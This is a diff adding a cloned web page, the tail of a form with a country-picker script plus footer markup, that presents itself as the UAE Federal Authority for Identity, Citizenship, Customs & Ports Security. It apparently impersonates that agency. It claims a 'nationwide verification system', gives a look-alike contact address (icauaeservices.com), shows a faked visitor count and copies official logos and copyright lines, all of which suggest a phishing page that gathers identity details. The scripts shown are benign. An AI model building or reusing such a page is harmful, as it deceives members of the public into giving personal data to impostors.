+		{ code: 'jp', name: 'Japan' },
+		{ code: 'jo', name: 'Jordan' },
+		{ code: 'kz', name: 'Kazakhstan' },
+		{ code: 'ke', name: 'Kenya' },
+		{ code: 'ki', name: 'Kiribati' },
+		{ code: 'kp', name: 'Korea (North)' },
+		{ code: 'kr', name: 'Korea (South)' },
+		{ code: 'kw', name: 'Kuwait' },
+		{ code: 'kg', name: 'Kyrgyzstan' },
+		{ code: 'la', name: 'Laos' },
+		{ code: 'lv', name: 'Latvia' },
+		{ code: 'lb', name: 'Lebanon' },
+		{ code: 'ls', name: 'Lesotho' },
+		{ code: 'lr', name: 'Liberia' },
+		{ code: 'ly', name: 'Libya' },
+		{ code: 'li', name: 'Liechtenstein' },
+		{ code: 'lt', name: 'Lithuania' },
+		{ code: 'lu', name: 'Luxembourg' },
+		{ code: 'mg', name: 'Madagascar' },
+		{ code: 'mw', name: 'Malawi' },
+		{ code: 'my', name: 'Malaysia' },
+		{ code: 'mv', name: 'Maldives' },
+		{ code: 'ml', name: 'Mali' },
+		{ code: 'mt', name: 'Malta' },
+		{ code: 'mh', name: 'Marshall Islands' },
+		{ code: 'mr', name: 'Mauritania' },
+		{ code: 'mu', name: 'Mauritius' },
+		{ code: 'mx', name: 'Mexico' },
+		{ code: 'fm', name: 'Micronesia' },
+		{ code: 'md', name: 'Moldova' },
+		{ code: 'mc', name: 'Monaco' },
+		{ code: 'mn', name: 'Mongolia' },
+		{ code: 'me', name: 'Montenegro' },
+		{ code: 'ma', name: 'Morocco' },
+		{ code: 'mz', name: 'Mozambique' },
+		{ code: 'mm', name: 'Myanmar' },
+		{ code: 'na', name: 'Namibia' },
+		{ code: 'nr', name: 'Nauru' },
+		{ code: 'np', name: 'Nepal' },
+		{ code: 'nl', name: 'Netherlands' },
+		{ code: 'nz', name: 'New Zealand' },
+		{ code: 'ni', name: 'Nicaragua' },
+		{ code: 'ne', name: 'Niger' },
+		{ code: 'ng', name: 'Nigeria' },
+		{ code: 'mk', name: 'North Macedonia' },
+		{ code: 'no', name: 'Norway' },
+		{ code: 'om', name: 'Oman' },
+		{ code: 'pk', name: 'Pakistan' },
+		{ code: 'pw', name: 'Palau' },
+		{ code: 'ps', name: 'Palestine' },
+		{ code: 'pa', name: 'Panama' },
+		{ code: 'pg', name: 'Papua New Guinea' },
+		{ code: 'py', name: 'Paraguay' },
+		{ code: 'pe', name: 'Peru' },
+		{ code: 'ph', name: 'Philippines' },
+		{ code: 'pl', name: 'Poland' },
+		{ code: 'pt', name: 'Portugal' },
+		{ code: 'qa', name: 'Qatar' },
+		{ code: 'ro', name: 'Romania' },
+		{ code: 'ru', name: 'Russia' },
+		{ code: 'rw', name: 'Rwanda' },
+		{ code: 'kn', name: 'Saint Kitts and Nevis' },
+		{ code: 'lc', name: 'Saint Lucia' },
+		{ code: 'vc', name: 'Saint Vincent and the Grenadines' },
+		{ code: 'ws', name: 'Samoa' },
+		{ code: 'sm', name: 'San Marino' },
+		{ code: 'st', name: 'Sao Tome and Principe' },
+		{ code: 'sa', name: 'Saudi Arabia' },
+		{ code: 'sn', name: 'Senegal' },
+		{ code: 'rs', name: 'Serbia' },
+		{ code: 'sc', name: 'Seychelles' },
+		{ code: 'sl', name: 'Sierra Leone' },
+		{ code: 'sg', name: 'Singapore' },
+		{ code: 'sk', name: 'Slovakia' },
+		{ code: 'si', name: 'Slovenia' },
+		{ code: 'sb', name: 'Solomon Islands' },
+		{ code: 'so', name: 'Somalia' },
+		{ code: 'za', name: 'South Africa' },
+		{ code: 'ss', name: 'South Sudan' },
+		{ code: 'es', name: 'Spain' },
+		{ code: 'lk', name: 'Sri Lanka' },
+		{ code: 'sd', name: 'Sudan' },
+		{ code: 'sr', name: 'Suriname' },
+		{ code: 'se', name: 'Sweden' },
+		{ code: 'ch', name: 'Switzerland' },
+		{ code: 'sy', name: 'Syria' },
+		{ code: 'tw', name: 'Taiwan' },
+		{ code: 'tj', name: 'Tajikistan' },
+		{ code: 'tz', name: 'Tanzania' },
+		{ code: 'th', name: 'Thailand' },
+		{ code: 'tl', name: 'Timor-Leste' },
+		{ code: 'tg', name: 'Togo' },
+		{ code: 'to', name: 'Tonga' },
+		{ code: 'tt', name: 'Trinidad and Tobago' },
+		{ code: 'tn', name: 'Tunisia' },
+		{ code: 'tr', name: 'Turkey' },
+		{ code: 'tm', name: 'Turkmenistan' },
+		{ code: 'tv', name: 'Tuvalu' },
+		{ code: 'ug', name: 'Uganda' },
+		{ code: 'ua', name: 'Ukraine' },
+		{ code: 'gb', name: 'United Kingdom' },
+		{ code: 'us', name: 'United States' },
+		{ code: 'uy', name: 'Uruguay' },
+		{ code: 'uz', name: 'Uzbekistan' },
+		{ code: 'vu', name: 'Vanuatu' },
+		{ code: 'va', name: 'Vatican City' },
+		{ code: 've', name: 'Venezuela' },
+		{ code: 'vn', name: 'Vietnam' },
+		{ code: 'ye', name: 'Yemen' },
+		{ code: 'zm', name: 'Zambia' },
+		{ code: 'zw', name: 'Zimbabwe' }
+	];
+
+	const countryDropdown = document.querySelector('.custom-country-dropdown');
+	if (countryDropdown) {
+		const countryDisplay = countryDropdown.querySelector('.country-display');
+		const dropdownList = countryDropdown.querySelector('.country-dropdown-list');
+		const searchInput = countryDropdown.querySelector('.country-search');
+		const countriesList = countryDropdown.querySelector('.countries');
+		const hiddenInput = countryDropdown.querySelector('input[name="countrytext-427"]');
+		const flagIcon = countryDropdown.querySelector('.flag-icon');
+		const countryText = countryDropdown.querySelector('.country-text');
+
+		function renderCountries(countries) {
+			countriesList.innerHTML = '';
+			countries.forEach(country => {
+				const li = document.createElement('li');
+				li.className = 'country-item';
+				li.innerHTML = `
+					<span class="flag-icon flag-icon-${country.code}"></span>
+					<span class="country-name">${country.name}</span>
+				`;
+				li.addEventListener('click', () => selectCountry(country));
+				countriesList.appendChild(li);
+			});
+		}
+
+		function selectCountry(country) {
+			flagIcon.className = `flag-icon flag-icon-${country.code}`;
+			countryText.textContent = country.name;
+			hiddenInput.value = country.name;
+			closeDropdown();
+		}
+
+		function openDropdown() {
+			countryDropdown.classList.add('open');
+			countryDisplay.classList.add('active');
+			searchInput.focus();
+		}
+
+		function closeDropdown() {
+			countryDropdown.classList.remove('open');
+			countryDisplay.classList.remove('active');
+			searchInput.value = '';
+			renderCountries(countryData);
+		}
+
+		// Event listeners
+		countryDisplay.addEventListener('click', (e) => {
+			e.preventDefault();
+			e.stopPropagation();
+			if (countryDropdown.classList.contains('open')) {
+				closeDropdown();
+			} else {
+				openDropdown();
+			}
+		});
+
+		searchInput.addEventListener('input', (e) => {
+			const query = e.target.value.toLowerCase();
+			const filtered = countryData.filter(country => 
+				country.name.toLowerCase().includes(query)
+			);
+			renderCountries(filtered);
+		});
+
+		// Close dropdown when clicking outside
+		document.addEventListener('click', (e) => {
+			if (!countryDropdown.contains(e.target)) {
+				closeDropdown();
+			}
+		});
+
+		// Initialize
+		renderCountries(countryData);
+	}
+});
+</script></div><div class="wpcf7-response-output" aria-hidden="true"></div>
+</form>
+</div>
+            </div>
+
+
+        				</div>
+				</div>
+					</div>
+				</div>
+		<div class="elementor-element elementor-element-7bda2d43 e-flex e-con-boxed e-con e-child" data-id="7bda2d43" data-element_type="container">
+					<div class="e-con-inner">
+				<div class="elementor-element elementor-element-2115b9fc animated-fast exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="2115b9fc" data-element_type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">WE ARE VERIFYING ALL UAE STATES.</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-716eecb animated-fast exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="716eecb" data-element_type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>In an ongoing commitment to safety and security, the UAE has implemented a rigorous nationwide verification system.</p><p>This system ensures thorough identification and validation of individuals across the country, contributing to a secure environment for both residents and visitors.</p>								</div>
+				</div>
+		<div class="elementor-element elementor-element-41986287 e-flex e-con-boxed e-con e-child" data-id="41986287" data-element_type="container">
+					<div class="e-con-inner">
+				<div class="elementor-element elementor-element-43414f49 animated-fast elementor-icon-list--layout-traditional elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-invisible elementor-widget elementor-widget-icon-list" data-id="43414f49" data-element_type="widget" data-settings="{&quot;_animation&quot;:&quot;slideInUp&quot;}" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="fas fa-envelope"></i>						</span>
+										<span class="elementor-icon-list-text"><b>Email:</b>  mail@icauaeservices.com</span>
+									</li>
+								<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="fas fa-map-marker-alt"></i>						</span>
+										<span class="elementor-icon-list-text"><b>Address:</b>  P.O. Box 1493 Dubai- United Arab Emirates</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+					</div>
+				</div>
+					</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-2a8b86f4 e-con-full elementor-hidden-mobile e-flex e-con e-child" data-id="2a8b86f4" data-element_type="container">
+				</div>
+					</div>
+				</div>
+				</div>
+		
+		
+			</div>
+
+	
+</main>
+
+			<div data-elementor-type="footer" data-elementor-id="82" class="elementor elementor-82 elementor-location-footer" data-elementor-post-type="elementor_library">
+			<div class="elementor-element elementor-element-bf4b5c7 e-con-full elementor-hidden-desktop elementor-hidden-tablet e-flex e-con e-parent" data-id="bf4b5c7" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+		<div class="elementor-element elementor-element-5648046 e-flex e-con-boxed e-con e-child" data-id="5648046" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+					<div class="e-con-inner">
+		<div class="elementor-element elementor-element-0defc10 e-con-full e-flex e-con e-child" data-id="0defc10" data-element_type="container">
+				<div class="elementor-element elementor-element-47d3943 elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="47d3943" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="3213" height="616" src="../wp-content/uploads/2024/12/icalogo-1.png" class="attachment-full size-full wp-image-3252" alt=""  sizes="(max-width: 3213px) 100vw, 3213px" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-dbfa7d2 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="dbfa7d2" data-element_type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Email: mail@icauaeservices.com</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-300a287 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="300a287" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Copyright © 2024 Federal Authority for Identity, Citizenship, Customs &amp; Ports Security | All Right Reserved.</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-dbedd10 elementor-hidden-mobile exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="dbedd10" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>This site is best viewed in 1366&#215;768 screen resolution</p>								</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-44f1cb5 e-con-full e-flex e-con e-child" data-id="44f1cb5" data-element_type="container">
+				<div class="elementor-element elementor-element-f1675fe elementor-align-center elementor-widget__width-auto elementor-hidden-mobile elementor-icon-list--layout-traditional elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-icon-list" data-id="f1675fe" data-element_type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="feather icon-phone-call"></i>						</span>
+										<span class="elementor-icon-list-text">Contact</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-498affa elementor-hidden-mobile elementor-icon-list--layout-traditional elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-icon-list" data-id="498affa" data-element_type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<a href="../index.html">
+
+											<span class="elementor-icon-list-text">Home</span>
+											</a>
+									</li>
+								<li class="elementor-icon-list-item">
+											<a href="../about/index.html">
+
+											<span class="elementor-icon-list-text">About</span>
+											</a>
+									</li>
+								<li class="elementor-icon-list-item">
+											<a href="../contact/index.html">
+
+											<span class="elementor-icon-list-text">Need help!</span>
+											</a>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-b15e318 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-html" data-id="b15e318" data-element_type="widget" data-widget_type="html.default">
+				<div class="elementor-widget-container">
+					<div id="scroll-to-top-btn">
+  <a href="#" id="scrollToTop"><i class="fas fa-chevron-up"></i></a>
+</div>
+
+<style>
+  #scroll-to-top-btn {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    z-index: 99;
+  }
+
+  #scrollToTop {
+    display: block;
+    width: 40px;
+    height: 40px;
+    line-height: 40px;
+    text-align: center;
+    background-color: #B79A6D;
+    color: white;
+    border-radius: 50%;
+    text-decoration: none;
+    transition: opacity 0.2s ease-in-out;
+  }
+
+  #scrollToTop:hover {
+    opacity: 0.7;
+  }
+</style>
+
+<script>
+  jQuery(document).ready(function($) {
+    $(window).scroll(function() {
+      if ($(this).scrollTop() > 100) {
+        $('#scrollToTop').fadeIn();
+      } else {
+        $('#scrollToTop').fadeOut();
+      }
+    });
+
+    $('#scrollToTop').click(function() {
+      $('html, body').animate({scrollTop : 0},800);
+      return false;
+    });
+  });
+</script>
+
+				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-2758761 e-con-full e-flex e-con e-child" data-id="2758761" data-element_type="container">
+				<div class="elementor-element elementor-element-e09281a exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="e09281a" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Visitors Counter</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-8f324e1 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-counter" data-id="8f324e1" data-element_type="widget" data-widget_type="counter.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-counter">
+			<div class="elementor-counter-title">Visitors </div>			<div class="elementor-counter-number-wrapper">
+				<span class="elementor-counter-number-prefix"></span>
+				<span class="elementor-counter-number" data-duration="2000" data-to-value="78823576" data-from-value="0" data-delimiter=",">0</span>
+				<span class="elementor-counter-number-suffix"></span>
+			</div>
+		</div>
+						</div>
+				</div>
+		<div class="elementor-element elementor-element-6792b38 e-con-full e-flex e-con e-child" data-id="6792b38" data-element_type="container">
+				<div class="elementor-element elementor-element-1408a18 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="1408a18" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Social Links</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-6f22c58 elementor-grid-4 elementor-grid-mobile-4 e-grid-align-mobile-left elementor-shape-circle e-grid-align-center exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-social-icons" data-id="6f22c58" data-element_type="widget" data-widget_type="social-icons.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-social-icons-wrapper elementor-grid" role="list">
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-facebook elementor-repeater-item-38f7dbf" target="_blank">
+						<span class="elementor-screen-only">Facebook</span>
+						<i class="fab fa-facebook"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-twitter elementor-repeater-item-2e464fc" target="_blank">
+						<span class="elementor-screen-only">Twitter</span>
+						<i class="fab fa-twitter"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-youtube elementor-repeater-item-b9fa2f5" target="_blank">
+						<span class="elementor-screen-only">Youtube</span>
+						<i class="fab fa-youtube"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-icon-wifi elementor-repeater-item-21deed9" target="_blank">
+						<span class="elementor-screen-only">Icon-wifi</span>
+						<i class="feather icon-wifi"></i>					</a>
+				</span>
+					</div>
+						</div>
+				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-ad2a2fe e-con-full e-flex e-con e-child" data-id="ad2a2fe" data-element_type="container">
+				<div class="elementor-element elementor-element-8bde829 elementor-widget__width-auto elementor-hidden-mobile exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="8bde829" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="58" height="58" src="../wp-content/uploads/2024/12/6QgpYCnuj8H-1.png" class="attachment-full size-full wp-image-3244" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-99216c7 elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="99216c7" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="140" height="65" src="../wp-content/uploads/2019/10/uae.logo_.png" class="attachment-full size-full wp-image-1788" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-bc5e18e elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="bc5e18e" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="140" height="65" src="../wp-content/uploads/2019/10/tawasul.png" class="attachment-full size-full wp-image-1787" alt="" />															</div>
+				</div>
+				</div>
+					</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-61b0047 e-con-full elementor-hidden-mobile e-flex e-con e-parent" data-id="61b0047" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+		<div class="elementor-element elementor-element-9009f31 e-flex e-con-boxed e-con e-child" data-id="9009f31" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+					<div class="e-con-inner">
+		<div class="elementor-element elementor-element-a94f0ab e-con-full e-flex e-con e-child" data-id="a94f0ab" data-element_type="container">
+				<div class="elementor-element elementor-element-2a11182 elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="2a11182" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="3213" height="616" src="../wp-content/uploads/2024/12/icalogo-1.png" class="attachment-full size-full wp-image-3252" alt=""  sizes="(max-width: 3213px) 100vw, 3213px" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-d66f04a exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-heading" data-id="d66f04a" data-element_type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Email: mail@icauaeservices.com</h2>				</div>
+				</div>
+				<div class="elementor-element elementor-element-73cbc91 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="73cbc91" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Copyright © 2024 Federal Authority for Identity, Citizenship, Customs &amp; Ports Security | All Right Reserved.</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-ffde04b elementor-hidden-mobile exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="ffde04b" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>This site is best viewed in 1366&#215;768 screen resolution</p>								</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-f6af9cf e-con-full e-flex e-con e-child" data-id="f6af9cf" data-element_type="container">
+				<div class="elementor-element elementor-element-6a8bd2c elementor-align-center elementor-widget__width-auto elementor-hidden-mobile elementor-icon-list--layout-traditional elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-icon-list" data-id="6a8bd2c" data-element_type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="feather icon-phone-call"></i>						</span>
+										<span class="elementor-icon-list-text">Contact</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-5d652d8 elementor-hidden-mobile elementor-icon-list--layout-traditional elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-icon-list" data-id="5d652d8" data-element_type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items">
+							<li class="elementor-icon-list-item">
+											<a href="../index.html">
+
+											<span class="elementor-icon-list-text">Home</span>
+											</a>
+									</li>
+								<li class="elementor-icon-list-item">
+											<a href="../about/index.html">
+
+											<span class="elementor-icon-list-text">About</span>
+											</a>
+									</li>
+								<li class="elementor-icon-list-item">
+											<a href="../contact/index.html">
+
+											<span class="elementor-icon-list-text">Need help!</span>
+											</a>
+									</li>
+						</ul>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-cb0bcbf exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-html" data-id="cb0bcbf" data-element_type="widget" data-widget_type="html.default">
+				<div class="elementor-widget-container">
+					<div id="scroll-to-top-btn">
+  <a href="#" id="scrollToTop"><i class="fas fa-chevron-up"></i></a>
+</div>
+
+<style>
+  #scroll-to-top-btn {
+    position: fixed;
+    bottom: 20px;
+    right: 20px;
+    z-index: 99;
+  }
+
+  #scrollToTop {
+    display: block;
+    width: 40px;
+    height: 40px;
+    line-height: 40px;
+    text-align: center;
+    background-color: #B79A6D;
+    color: white;
+    border-radius: 50%;
+    text-decoration: none;
+    transition: opacity 0.2s ease-in-out;
+  }
+
+  #scrollToTop:hover {
+    opacity: 0.7;
+  }
+</style>
+
+<script>
+  jQuery(document).ready(function($) {
+    $(window).scroll(function() {
+      if ($(this).scrollTop() > 100) {
+        $('#scrollToTop').fadeIn();
+      } else {
+        $('#scrollToTop').fadeOut();
+      }
+    });
+
+    $('#scrollToTop').click(function() {
+      $('html, body').animate({scrollTop : 0},800);
+      return false;
+    });
+  });
+</script>
+
+				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-3f0ec95 e-con-full e-flex e-con e-child" data-id="3f0ec95" data-element_type="container">
+				<div class="elementor-element elementor-element-44f8836 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="44f8836" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Visitors Counter</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-7361ce1 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-counter" data-id="7361ce1" data-element_type="widget" data-widget_type="counter.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-counter">
+			<div class="elementor-counter-title">Visitors</div>			<div class="elementor-counter-number-wrapper">
+				<span class="elementor-counter-number-prefix"></span>
+				<span class="elementor-counter-number" data-duration="2000" data-to-value="78823576" data-from-value="0" data-delimiter=",">0</span>
+				<span class="elementor-counter-number-suffix"></span>
+			</div>
+		</div>
+						</div>
+				</div>
+		<div class="elementor-element elementor-element-95e3054 e-con-full e-flex e-con e-child" data-id="95e3054" data-element_type="container">
+				<div class="elementor-element elementor-element-83f2bec exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-text-editor" data-id="83f2bec" data-element_type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Social Links</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-e00b5be elementor-grid-4 elementor-grid-mobile-4 e-grid-align-mobile-left elementor-shape-circle e-grid-align-center exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-social-icons" data-id="e00b5be" data-element_type="widget" data-widget_type="social-icons.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-social-icons-wrapper elementor-grid" role="list">
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-facebook elementor-repeater-item-38f7dbf" target="_blank">
+						<span class="elementor-screen-only">Facebook</span>
+						<i class="fab fa-facebook"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-twitter elementor-repeater-item-2e464fc" target="_blank">
+						<span class="elementor-screen-only">Twitter</span>
+						<i class="fab fa-twitter"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-youtube elementor-repeater-item-b9fa2f5" target="_blank">
+						<span class="elementor-screen-only">Youtube</span>
+						<i class="fab fa-youtube"></i>					</a>
+				</span>
+							<span class="elementor-grid-item" role="listitem">
+					<a class="elementor-icon elementor-social-icon elementor-social-icon-icon-wifi elementor-repeater-item-21deed9" target="_blank">
+						<span class="elementor-screen-only">Icon-wifi</span>
+						<i class="feather icon-wifi"></i>					</a>
+				</span>
+					</div>
+						</div>
+				</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-3306eaa e-con-full e-flex e-con e-child" data-id="3306eaa" data-element_type="container">
+				<div class="elementor-element elementor-element-62cc216 elementor-widget__width-auto elementor-hidden-mobile exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="62cc216" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="58" height="58" src="../wp-content/uploads/2024/12/6QgpYCnuj8H-1.png" class="attachment-full size-full wp-image-3244" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-dc1d2f1 elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="dc1d2f1" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="140" height="65" src="../wp-content/uploads/2019/10/uae.logo_.png" class="attachment-full size-full wp-image-1788" alt="" />															</div>
+				</div>
+				<div class="elementor-element elementor-element-ece688a elementor-widget__width-auto exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-image" data-id="ece688a" data-element_type="widget" data-widget_type="image.default">
+				<div class="elementor-widget-container">
+															<img width="140" height="65" src="../wp-content/uploads/2019/10/tawasul.png" class="attachment-full size-full wp-image-1787" alt="" />															</div>
+				</div>
+				</div>
+					</div>
+				</div>
+				</div>
+		<div class="elementor-element elementor-element-9483970 e-flex e-con-boxed e-con e-parent" data-id="9483970" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+					<div class="e-con-inner">
+				<div class="elementor-element elementor-element-5a37f84 elementor-icon-list--layout-inline elementor-mobile-align-left elementor-list-item-link-full_width exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-icon-list" data-id="5a37f84" data-element_type="widget" data-widget_type="icon-list.default">
+				<div class="elementor-widget-container">
+							<ul class="elementor-icon-list-items elementor-inline-items">
+							<li class="elementor-icon-list-item elementor-inline-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="remixicon ri-checkbox-blank-circle-fill"></i>						</span>
+										<span class="elementor-icon-list-text">Disclaimer</span>
+									</li>
+								<li class="elementor-icon-list-item elementor-inline-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="remixicon ri-checkbox-blank-circle-fill"></i>						</span>
+										<span class="elementor-icon-list-text">Terms & Conditions</span>
+									</li>
+								<li class="elementor-icon-list-item elementor-inline-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="remixicon ri-checkbox-blank-circle-fill"></i>						</span>
+										<span class="elementor-icon-list-text">Privacy Policy</span>
+									</li>
+								<li class="elementor-icon-list-item elementor-inline-item">
+											<span class="elementor-icon-list-icon">
+							<i aria-hidden="true" class="remixicon ri-checkbox-blank-circle-fill"></i>						</span>
+										<span class="elementor-icon-list-text">Copyright</span>
+									</li>
+						</ul>
+						</div>
+				</div>
+					</div>
+				</div>
+		<div class="elementor-element elementor-element-33dc461 e-flex e-con-boxed e-con e-parent" data-id="33dc461" data-element_type="container" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+					<div class="e-con-inner">
+				<div class="elementor-element elementor-element-5427977 exad-sticky-section-no exad-glass-effect-no elementor-widget elementor-widget-spacer" data-id="5427977" data-element_type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+					</div>
+				</div>
+				</div>
+		
+<script type="speculationrules">
+{"prefetch":[{"source":"document","where":{"and":[{"href_matches":"\/*"},{"not":{"href_matches":["\/wp-*.php","\/wp-admin\/*","\/wp-content\/uploads\/*","\/wp-content\/*","\/wp-content\/plugins\/*","\/wp-content\/themes\/hello-elementor\/*","\/*\\?(.+)"]}},{"not":{"selector_matches":"a[rel~=\"nofollow\"]"}},{"not":{"selector_matches":".no-prefetch, .no-prefetch a"}}]},"eagerness":"conservative"}]}
+</script>
